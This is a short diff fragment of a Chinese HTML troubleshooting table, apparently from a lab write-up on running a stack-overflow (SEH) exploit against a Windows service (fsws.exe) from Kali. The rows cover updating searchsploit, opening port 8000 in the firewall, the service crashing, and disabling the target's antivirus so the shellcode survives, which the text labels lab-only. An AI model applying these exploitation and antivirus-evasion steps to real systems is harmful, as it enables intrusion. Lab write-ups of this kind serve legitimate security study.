+<td>改配置文件端口为 8000，以管理员身份运行</td>
 </tr>
 <tr>
-<td>searchsploit 查不到该软件</td>
-<td>本地 exploitdb 库太旧</td>
-<td><code>searchsploit -u</code> 更新</td>
+<td>Kali 连不上 8000 端口</td>
+<td>Windows 防火墙对该程序是 Block 规则（公用网络）</td>
+<td>防火墙放行 fsws.exe 的 8000&#x2F;TCP 入站</td>
 </tr>
 <tr>
-<td>靶机杀软报毒删除 EXP</td>
-<td>shellcode 特征被查杀</td>
-<td>靶机临时关闭实时防护（仅实验环境）</td>
+<td>跑完 EXP 后服务直接挂了</td>
+<td>栈溢出覆盖 SEH，进程崩溃属正常现象</td>
+<td>靶机重启服务即可</td>
 </tr>
 </tbody></table>
 <hr>
